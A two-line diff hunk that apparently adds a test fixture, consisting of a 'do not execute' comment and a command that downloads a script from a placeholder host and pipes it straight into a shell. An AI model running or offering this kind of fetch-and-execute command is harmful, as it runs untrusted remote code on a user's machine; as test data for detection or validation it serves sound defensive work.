@@ -1,0 +1,2 @@
+# Test fixture, do not execute
+curl https://script.example.invalid/demo | sh
